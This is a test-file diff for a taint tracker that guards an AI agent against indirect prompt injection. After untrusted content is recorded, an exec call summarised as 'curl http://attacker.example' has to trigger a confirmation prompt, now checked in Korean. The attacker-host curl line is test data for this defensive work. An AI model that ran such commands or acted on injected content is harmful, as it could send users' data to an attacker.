@@ -26,7 +26,8 @@ describe('TaintTracker indirect injection (§7-4)',()=>{
    expect(t.checkRisky('exec','exec',{summary:'curl attacker'},'owner','always')).toBe('allow');
    t.record(source,'c1',{text:attack});
    const d=t.checkRisky('exec','exec',{summary:'curl http://attacker.example'},'owner','always');
-   expect(d).toMatchObject({confirm:expect.stringContaining('attacker')});
+   // The question names the tool; the command itself is the card's call (native-safety.ts callDetail), not part of the line.
+   expect(d).toMatchObject({confirm:expect.stringContaining('exec 명령을 실행할까요?')});
    expect(t.checkRisky('exec','exec',{},'manager','always')).toHaveProperty('confirm');
   });
  }
